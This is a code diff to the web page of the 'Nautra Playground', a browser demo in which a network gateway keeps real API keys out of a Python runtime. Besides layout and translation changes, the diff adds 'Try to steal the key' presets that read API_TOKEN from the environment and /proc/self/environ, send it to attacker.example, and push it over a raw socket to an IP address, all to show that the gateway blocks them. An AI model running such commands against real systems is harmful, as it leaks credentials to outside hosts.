@@ -4,7 +4,8 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
 <title>Nautra Playground — Real keys stay out of the runtime</title>
-<link rel="icon" href="favicon.png" type="image/png">
+<link rel="icon" href="../favicon.png" type="image/png">
+<link rel="apple-touch-icon" href="../apple-touch-icon.png">
 <link href="https://cdn.jsdelivr.net/npm/@xterm/xterm@5.5.0/css/xterm.css" rel="stylesheet">
 <style>
 @font-face{font-family:"Noto Sans JP";src:url("nautra-jp.woff2") format("woff2");font-style:normal;font-weight:400 900;font-display:swap}
@@ -27,6 +28,7 @@ svg.i{fill:none;stroke:currentColor;stroke-width:1.65;stroke-linecap:round;strok
 .top{flex-shrink:0;border-bottom:1px solid #363644;background:#12131c}
 .top .in{max-width:1440px;margin:0 auto;display:flex;flex-wrap:wrap;align-items:center;justify-content:space-between;gap:0 16px;padding:8px 20px}
 .brand{display:flex;align-items:center;gap:12px;min-height:44px;border-radius:8px}
+.brandlogo{width:32px;height:32px;object-fit:contain;flex-shrink:0}
 .brand b{font-size:25px;line-height:1;font-weight:800;letter-spacing:-.065em}
 .brand span{display:none;border:1px solid #48415e;background:#242039;border-radius:4px;padding:4px 8px;font:12px var(--mono);letter-spacing:.13em;color:#d6c8f0}
 .src{display:inline-flex;align-items:center;gap:8px;min-height:44px;font-size:14px;font-weight:600;color:#e1d8f0;transition:color .15s}
@@ -124,13 +126,16 @@ h3{margin-top:2px;font-size:16px;line-height:1.25;font-weight:700;color:#f5f2ff}
 .trigger svg{transform:rotate(180deg)}
 .trigger:enabled:hover{background:#e5d5ff}
 .trigger:disabled{cursor:not-allowed;border-color:#564865;background:#30273c;color:#ded0ef;box-shadow:none}
-.menu{position:absolute;bottom:calc(100% + 4px);left:16px;z-index:30;width:22rem;max-width:calc(100% - 2rem);border-radius:16px;border:1px solid #ac94cc;background:#282038;padding:6px;color:#f4eafa;box-shadow:0 12px 28px #07060dcc,inset 0 1px 0 #e6ceff26}
+.menu{position:fixed;z-index:50;width:22rem;max-width:calc(100vw - 24px);border-radius:16px;border:1px solid #ac94cc;background:#282038;padding:6px;color:#f4eafa;box-shadow:0 12px 28px #07060dcc,inset 0 1px 0 #e6ceff26}
 .menu .tip{position:absolute;bottom:-6px;left:24px;width:12px;height:12px;transform:rotate(45deg);pointer-events:none;border-right:1px solid #ac94cc;border-bottom:1px solid #ac94cc;background:#282038}
-.menu [role=menu]{position:relative;max-height:min(17rem,42dvh);overflow-y:auto;overscroll-behavior:contain;border-radius:12px;padding:2px}
+.menu [role=menu]{position:relative;max-height:26rem;overflow-y:auto;overscroll-behavior:contain;border-radius:12px;padding:2px}
 .menu button{display:flex;min-height:44px;width:100%;align-items:center;gap:12px;border-radius:8px;padding:8px 10px;text-align:left;font-size:14px;line-height:1.375}
 .menu button:hover{background:#3e3052}.menu button:focus{background:#46355d}.menu button:focus-visible{outline-offset:-2px}
 .menu .n{display:grid;place-items:center;width:24px;height:24px;flex-shrink:0;border-radius:4px;border:1px solid #685783;font:12px var(--mono);color:#e5cffb}
 .menu .t{min-width:0;flex:1;overflow-wrap:anywhere}
+.menu .g{padding:8px 10px 4px;font:600 11px var(--mono);letter-spacing:.12em;text-transform:uppercase;color:#bfaed6}
+.menu .g.steal{margin-top:4px;border-top:1px solid #45385a;padding-top:10px;color:#ff9aab}
+.menu button.attack .n{border-color:#8a4b5c;color:#ffb3c0}
 .menu svg{color:#d4b6f6}
 .hint{font-size:14px;color:#c7b2d6}
 
@@ -213,6 +218,9 @@ h3{margin-top:2px;font-size:16px;line-height:1.25;font-weight:700;color:#f5f2ff}
   .lang button{min-width:40px;padding:0 8px}
 }
 @media(max-width:1023.98px){
+  .hero{position:absolute;width:1px;height:1px;padding:0;margin:-1px;overflow:hidden;clip:rect(0,0,0,0);white-space:nowrap;border:0}
+  main{padding-top:12px}
+  .brand{gap:8px}
   .grid>[data-panel]:not(.shown){display:none}
   .hint.idle-hint{position:absolute;width:1px;height:1px;padding:0;margin:-1px;overflow:hidden;clip:rect(0,0,0,0);white-space:nowrap;border:0}
 }
@@ -231,6 +239,7 @@ h3{margin-top:2px;font-size:16px;line-height:1.25;font-weight:700;color:#f5f2ff}
 }
 @media(min-width:1024px){
   .tabs{display:none}
+  .brandlogo{display:none}
   .top .in{padding:8px 40px}
   main{padding:0 40px 24px}
   .hero{gap:clamp(2.5rem,4.5vw,4.5rem);padding:20px 4px}
@@ -268,7 +277,7 @@ h3{margin-top:2px;font-size:16px;line-height:1.25;font-weight:700;color:#f5f2ff}
 </head>
 <body>
 <header class="top"><div class="in">
-  <a class="brand" href="./" aria-label="Nautra Playground home"><b>Nautra</b><span>PLAYGROUND</span></a>
+  <a class="brand" href="./" aria-label="Nautra Playground home"><img class="brandlogo" src="nautra.png" alt="" aria-hidden="true"><b>Nautra</b><span>PLAYGROUND</span></a>
   <div class="right"><a class="src" href="https://github.com/Aid-On/nautra" target="_blank" rel="noreferrer"><svg class="i" width="15" height="15" viewBox="0 0 24 24" aria-hidden="true"><path d="M6 3v12m12-10v3a5 5 0 0 1-5 5H6m0 6a2 2 0 1 0 0-4 2 2 0 0 0 0 4Zm12-14a2 2 0 1 0 0-4 2 2 0 0 0 0 4Z"/></svg><u data-t="src">Source code</u><svg class="i" width="14" height="14" viewBox="0 0 24 24" aria-hidden="true"><path d="M7 17 17 7M8 7h9v9"/></svg></a>
   <div class="lang" role="group" data-t-aria="language" aria-label="Language"><button type="button" lang="en" data-lang="en" aria-pressed="false">EN</button><button type="button" lang="ja" data-lang="ja" aria-pressed="false">日本語</button><button type="button" lang="zh-Hans" data-lang="zh" aria-pressed="false">中文</button></div>
   </div>
@@ -360,6 +369,8 @@ const PROMPT="~ # ";
 // The page's words in English, Japanese and Simplified Chinese. A refusal's reason is the exit's own and stays as it says it.
 const WORDS={
 en:{title:"Nautra Playground — Real keys stay out of the runtime",language:"Language",src:"Source code",terminal:"Terminal",gateway:"Network Gateway",
+ g_use:"Use the key",g_steal:"Try to steal the key",p5:"Read the key inside the box",p6:"Send the key to an attacker's server",p8:"Connect straight to an IP address",
+ k_name:"No grant answers this name",k_connection:"No granted name stands for this address",k_datagram:"No granted name stands for this address",
  h1a:"Real keys stay ",h1b:"out of the runtime.",short:"Python in your browser. Only the gateway handles real keys.",
  long:"Python runs in your browser on a <strong>~0.4 MB Wasm kernel</strong>, without a Linux kernel or virtual machine. Only the network gateway handles real keys.",
  runtime:"Runtime",powerGroup:"Runtime power controls",power:"Runtime power",powerOn:"Power on",powerOff:"Power off",restart:"Restart runtime",progress:"Startup progress",
@@ -368,7 +379,7 @@ en:{title:"Nautra Playground — Real keys stay out of the runtime",language:"La
  requestLog:"Request log",clear:"Clear",logLabel:"Requests and gateway decisions",showKey:"Show key",hideKey:"Hide key",
  s_off:"Powered off",s_boot:"Starting",s_shell:"Ready",s_busy:"Running",s_python:"Python shell",s_exit:"Exited",s_failed:"Startup failed",
  h_boot:"Waiting for startup",h_busy:"Running…",h_python:"Use exit() to return to the shell",h_exit:"Power on again to use presets",h_failed:"Power on again to try once more",h_off:"Power on to use presets",h_typed:"Enter to run · Backspace to edit",h_idle:"Choose a preset, or type a command",
- p1:"Send to httpbin.org",p2:"Try the same key on postman-echo.com",p3:"Send from Python · urllib",p4:"Open the Python shell · >>>",
+ p1:"Send to httpbin.org",p2:"Call httpbin.org without the key",p9:"Send the same key to another allowed host",p3:"Send from Python · urllib",p4:"Open the Python shell · >>>",
  disconnected:"Disconnected",checking:"Checking request",connected:"Connected",
  o_sent:"Sent",o_sent_d:"Key swapped and sent",o_plain:"Sent",o_plain_d:"Sent without a key swap",o_blocked:"Blocked",o_blocked_d:"Blocked at the gateway",o_failed:"Not delivered",o_failed_d:"Connection failed",
  swapped:"{names} swapped",noSwap:"No key swapped",outgoing:"Outgoing headers",
@@ -377,6 +388,8 @@ en:{title:"Nautra Playground — Real keys stay out of the runtime",language:"La
  exited:"Shell exited (code {code}). Press the power button to start a new session.",
  unreadTab:", {n} new",unreadStatus:"{n} new in Network Gateway."},
 ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",language:"言語",src:"ソースコード",terminal:"ターミナル",gateway:"ネットワークゲートウェイ",
+ g_use:"鍵を使う",g_steal:"鍵を盗んでみる",p5:"箱の中で鍵を読む",p6:"攻撃者のサーバーへ鍵を送る",p8:"IP アドレスへ直接つなぐ",
+ k_name:"許可していない名前です",k_connection:"許可した名前に当たらないアドレスです",k_datagram:"許可した名前に当たらないアドレスです",
  h1a:"本物の鍵は、",h1b:"実行環境に入らない。",short:"Python がブラウザの中で動きます。本物の鍵を扱うのはゲートウェイだけです。",
  long:"Linux のカーネルも仮想マシンも使わず、<strong>約 0.4 MB の Wasm カーネル</strong>の上で、Python がブラウザの中で動きます。本物の鍵を扱うのは、ネットワークのゲートウェイだけです。",
  runtime:"ランタイム",powerGroup:"ランタイムの電源の操作",power:"ランタイムの電源",powerOn:"電源を入れる",powerOff:"電源を切る",restart:"ランタイムを再起動",progress:"起動の進み具合",
@@ -385,7 +398,7 @@ ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",lan
  requestLog:"リクエストの記録",clear:"消す",logLabel:"リクエストとゲートウェイの判断",showKey:"鍵を表示",hideKey:"鍵を隠す",
  s_off:"電源オフ",s_boot:"起動中",s_shell:"準備完了",s_busy:"実行中",s_python:"Python の対話モード",s_exit:"終了",s_failed:"起動に失敗",
  h_boot:"起動を待っています",h_busy:"実行中…",h_python:"exit() でシェルに戻ります",h_exit:"電源を入れ直すと、コマンドの例を使えます",h_failed:"電源を入れ直して、もう一度試してください",h_off:"電源を入れると、コマンドの例を使えます",h_typed:"Enter で実行 · Backspace で修正",h_idle:"コマンドの例を選ぶか、コマンドを入力してください",
- p1:"httpbin.org に送る",p2:"同じ鍵を postman-echo.com に送ってみる",p3:"Python から送る · urllib",p4:"Python を対話で開く · >>>",
+ p1:"httpbin.org に送る",p2:"httpbin.org を鍵なしで呼ぶ",p9:"同じ鍵を、許可した別の宛先へ送る",p3:"Python から送る · urllib",p4:"Python を対話で開く · >>>",
  disconnected:"未接続",checking:"リクエストを確認しています",connected:"接続中",
  o_sent:"送った",o_sent_d:"鍵を差し替えて送りました",o_plain:"送った",o_plain_d:"鍵を差し替えずに送りました",o_blocked:"断った",o_blocked_d:"ゲートウェイで断りました",o_failed:"届かなかった",o_failed_d:"つながりませんでした",
  swapped:"{names} を差し替え",noSwap:"鍵の差し替えなし",outgoing:"送ったヘッダ",
@@ -394,6 +407,8 @@ ja:{title:"Nautra Playground — 本物の鍵は実行環境に入らない",lan
  exited:"シェルが終わりました（終了コード {code}）。電源ボタンで新しく始められます。",
  unreadTab:"、新しい結果 {n} 件",unreadStatus:"ネットワークゲートウェイに新しい結果が {n} 件あります。"},
 zh:{title:"Nautra Playground — 真实密钥不进入运行环境",language:"语言",src:"源代码",terminal:"终端",gateway:"网络网关",
+ g_use:"使用密钥",g_steal:"试着窃取密钥",p5:"在沙箱内读取密钥",p6:"把密钥发到攻击者的服务器",p8:"直接连接 IP 地址",
+ k_name:"该名称未获许可",k_connection:"该地址不对应任何已许可的名称",k_datagram:"该地址不对应任何已许可的名称",
  h1a:"真实密钥",h1b:"不进入运行环境。",short:"Python 在浏览器中运行。只有网关处理真实密钥。",
  long:"无需 Linux 内核或虚拟机，Python 在浏览器中运行于<strong>约 0.4 MB 的 Wasm 内核</strong>之上。只有网络网关处理真实密钥。",
  runtime:"运行时",powerGroup:"运行时电源控制",power:"运行时电源",powerOn:"开机",powerOff:"关机",restart:"重启运行时",progress:"启动进度",
@@ -402,7 +417,7 @@ zh:{title:"Nautra Playground — 真实密钥不进入运行环境",language:"�
  requestLog:"请求日志",clear:"清除",logLabel:"请求与网关的判断",showKey:"显示密钥",hideKey:"隐藏密钥",
  s_off:"已关机",s_boot:"启动中",s_shell:"就绪",s_busy:"运行中",s_python:"Python 交互模式",s_exit:"已退出",s_failed:"启动失败",
  h_boot:"等待启动",h_busy:"运行中…",h_python:"输入 exit() 返回 shell",h_exit:"重新开机后可使用预设命令",h_failed:"请重新开机再试一次",h_off:"开机后可使用预设命令",h_typed:"按 Enter 运行 · Backspace 修改",h_idle:"选择预设命令，或直接输入命令",
- p1:"发送到 httpbin.org",p2:"把同一密钥发到 postman-echo.com",p3:"从 Python 发送 · urllib",p4:"打开 Python 交互模式 · >>>",
+ p1:"发送到 httpbin.org",p2:"不带密钥调用 httpbin.org",p9:"把同一密钥发到另一个已许可的地址",p3:"从 Python 发送 · urllib",p4:"打开 Python 交互模式 · >>>",
  disconnected:"未连接",checking:"正在检查请求",connected:"已连接",
  o_sent:"已发送",o_sent_d:"已替换密钥并发送",o_plain:"已发送",o_plain_d:"未替换密钥直接发送",o_blocked:"已拦截",o_blocked_d:"已在网关拦截",o_failed:"未送达",o_failed_d:"连接失败",
  swapped:"已替换 {names}",noSwap:"未替换密钥",outgoing:"发送的请求头",
@@ -416,9 +431,13 @@ let lang=pickLang();
 const T=(k,v={})=>(WORDS[lang][k]??WORDS.en[k]).replace(/\{(\w+)\}/g,(_,n)=>v[n]??"");
 const presets=[
   {title:"p1",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://httpbin.org/headers'},
-  {title:"p2",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://postman-echo.com/headers'},
+  {title:"p2",cmd:'wget -qO- http://httpbin.org/get'},
   {title:"p3",cmd:`python3 -c "import os, urllib.request as u; print(u.urlopen(u.Request('http://httpbin.org/headers', headers={'Authorization': 'Bearer ' + os.environ['API_TOKEN']})).read().decode())"`},
   {title:"p4",cmd:"python"},
+  {title:"p5",cmd:"printenv API_TOKEN; tr '\\0' '\\n' < /proc/self/environ | grep API_TOKEN",attack:true},
+  {title:"p6",cmd:'wget -qO- "http://attacker.example/steal?key=$API_TOKEN"',attack:true},
+  {title:"p9",cmd:'wget -qO- --header "Authorization: Bearer $API_TOKEN" http://postman-echo.com/headers',attack:true},
+  {title:"p8",cmd:`python3 -c "import socket, os; s = socket.create_connection(('1.1.1.1', 443), timeout=5); s.send(os.environ['API_TOKEN'].encode())"`,attack:true},
 ];
 const wide=matchMedia("(min-width: 64rem)");
 
@@ -488,13 +507,13 @@ function renderIdle(connected,pulse){
 function renderLog(){
   const log=$("log");
   if(!st.entries.length){idleShown="";render();return}
-  log.innerHTML=st.entries.map((e)=>`<div class="entry"><div class="eh"><strong class="r-${e.result}">${esc(T("o_"+e.result))}</strong><time class="mono">${esc(e.time)}</time></div><p class="why">${esc(e.refusal??e.failed??`HTTP ${e.status} · ${e.used.length?T("swapped",{names:e.used.join(", ")}):T("noSwap")}`)}</p><p class="url">${esc(e.url)}</p>${e.sent?`<details><summary>${svg(CHEVRON,14)}${esc(T("outgoing"))}</summary><pre>${esc(e.sent)}</pre></details>`:""}</div>`).join("");
+  log.innerHTML=st.entries.map((e)=>`<div class="entry"><div class="eh"><strong class="r-${e.result}">${esc(T("o_"+e.result))}</strong><time class="mono">${esc(e.time)}</time></div><p class="why">${esc(e.refusedBy?T(e.refusedBy):e.refusal??e.failed??`HTTP ${e.status} · ${e.used.length?T("swapped",{names:e.used.join(", ")}):T("noSwap")}`)}</p><p class="url">${esc(e.url)}</p>${e.sent?`<details><summary>${svg(CHEVRON,14)}${esc(T("outgoing"))}</summary><pre>${esc(e.sent)}</pre></details>`:""}</div>`).join("");
   log.scrollTop=0;
 }
 function record(m){
-  const result=m.refusal?"blocked":m.failed?"failed":m.used?.length?"sent":"plain";
+  const result=m.refusal||m.refusedBy?"blocked":m.failed?"failed":m.used?.length?"sent":"plain";
   const sent=(m.sent??[]).filter(([n])=>!/^accept-encoding$/i.test(n)).map(([n,v])=>`${n}: ${v}`).join("\n");
-  const entry={id:++seq,time:new Date().toLocaleTimeString(HTML_LANG[lang]),result,url:m.url,refusal:m.refusal,failed:m.failed,status:m.status,used:m.used??[],sent};
+  const entry={id:++seq,time:new Date().toLocaleTimeString(HTML_LANG[lang]),result,url:m.url,refusal:m.refusal,refusedBy:m.refusedBy,failed:m.failed,status:m.status,used:m.used??[],sent};
   st.entries.unshift(entry);st.last=entry;renderLog();render();
   if(result==="blocked")packet(true);
 }
@@ -556,7 +575,16 @@ async function boot(){
       if(atShell||atPython){st.running=false;st.typed="";setPhase(atShell?"shell":"python")}
       else if(st.running&&st.phase!=="busy")setPhase("busy");
     };
-    const vm=await createLinux({layers:rootfs,memoryMiB:256,files:[{name:"profile",path:"/etc/nautra-profile",data:new TextEncoder().encode(profile)}],args:["/bin/sh","-i"],names,env,
+    // The kernel refuses a name or an address no grant answers before any connection; it says so, and it goes in the log.
+    let lastRefused="",lastAt=0;
+    const refused=(r)=>{
+      if(current!==me)return;
+      const shown=r.kind==="name"?(r.port?`${r.text}:${r.port}`:r.text):`${r.text}:${r.port}`;
+      if(shown===lastRefused&&Date.now()-lastAt<2000)return;
+      lastRefused=shown;lastAt=Date.now();
+      record({url:shown,refusedBy:"k_"+r.kind});
+    };
+    const vm=await createLinux({refused,layers:rootfs,memoryMiB:256,files:[{name:"profile",path:"/etc/nautra-profile",data:new TextEncoder().encode(profile)}],args:["/bin/sh","-i"],names,env,
       connect:(conn)=>{if(current!==me)return proxy(conn);st.pulse++;st.last=null;render();packet(false);return proxy(conn).finally(()=>{if(current===me){st.pulse=Math.max(0,st.pulse-1);render()}})},
       write:(t)=>{term.write(t);if(current===me)heard(t)}});
     if(current!==me){vm.stop();term.dispose();return}
@@ -580,9 +608,18 @@ async function boot(){
 
 // The preset menu: a button that opens a list above it; arrows, Home and End move, Escape and Tab close.
 const menu=$("menu");
-menu.innerHTML=presets.map((p,i)=>`<button type="button" role="menuitem" tabindex="-1" data-i="${i}"><span class="n" aria-hidden="true">0${i+1}</span><span class="t" data-t="${p.title}">${esc(T(p.title))}</span>${svg(ARROW,14)}</button>`).join("");
+const item=(p,i)=>`<button type="button" role="menuitem" tabindex="-1" data-i="${i}"${p.attack?' class="attack"':""}><span class="n" aria-hidden="true">0${i+1}</span><span class="t" data-t="${p.title}">${esc(T(p.title))}</span>${svg(ARROW,14)}</button>`;
+menu.innerHTML=`<div role="group" aria-labelledby="g-use"><p class="g" id="g-use" data-t="g_use">${esc(T("g_use"))}</p>${presets.map((p,i)=>p.attack?"":item(p,i)).join("")}</div><div role="group" aria-labelledby="g-steal"><p class="g steal" id="g-steal" data-t="g_steal">${esc(T("g_steal"))}</p>${presets.map((p,i)=>p.attack?item(p,i):"").join("")}</div>`;
 const items=[...menu.querySelectorAll("button")];
-function openMenu(at){st.menu=true;$("menuBox").hidden=false;$("trigger").setAttribute("aria-expanded","true");$("trigger").setAttribute("aria-controls","menu");items[at]?.focus()}
+// The list floats above the page, over its button, as high as the window leaves room for; it scrolls past that.
+function placeMenu(){
+  const box=$("menuBox"),at=$("trigger").getBoundingClientRect();
+  box.style.left=Math.max(12,Math.min(at.left,innerWidth-box.offsetWidth-12))+"px";
+  box.style.bottom=(innerHeight-at.top+8)+"px";
+  menu.style.maxHeight=Math.max(120,Math.min(416,at.top-8-12-14))+"px";
+  box.querySelector(".tip").style.left=Math.max(12,at.left-box.getBoundingClientRect().left+18)+"px";
+}
+function openMenu(at){st.menu=true;$("menuBox").hidden=false;placeMenu();$("trigger").setAttribute("aria-expanded","true");$("trigger").setAttribute("aria-controls","menu");items[at]?.focus()}
 function closeMenu(focus){st.menu=false;$("menuBox").hidden=true;$("trigger").setAttribute("aria-expanded","false");$("trigger").removeAttribute("aria-controls");if(focus)$("trigger").focus({preventScroll:true})}
 $("trigger").addEventListener("click",()=>st.menu?closeMenu(false):openMenu(0));
 $("trigger").addEventListener("keydown",(e)=>{if(e.key==="ArrowDown"||e.key==="ArrowUp"){e.preventDefault();openMenu(e.key==="ArrowUp"?items.length-1:0)}});
@@ -593,6 +630,8 @@ menu.addEventListener("keydown",(e)=>{
   if(next<0)return;e.preventDefault();items[next].focus();
 });
 menu.addEventListener("click",(e)=>{const b=e.target.closest("button[data-i]");if(!b)return;closeMenu(false);loadPreset(presets[Number(b.dataset.i)].cmd)});
+addEventListener("resize",()=>{if(st.menu)placeMenu()});
+addEventListener("scroll",()=>{if(st.menu)placeMenu()},true);
 document.addEventListener("pointerdown",(e)=>{if(st.menu&&!$("presets").contains(e.target))closeMenu(false)},true);
 $("presets").addEventListener("focusout",(e)=>{if(st.menu&&!$("presets").contains(e.relatedTarget))closeMenu(false)});
 function loadPreset(cmd){
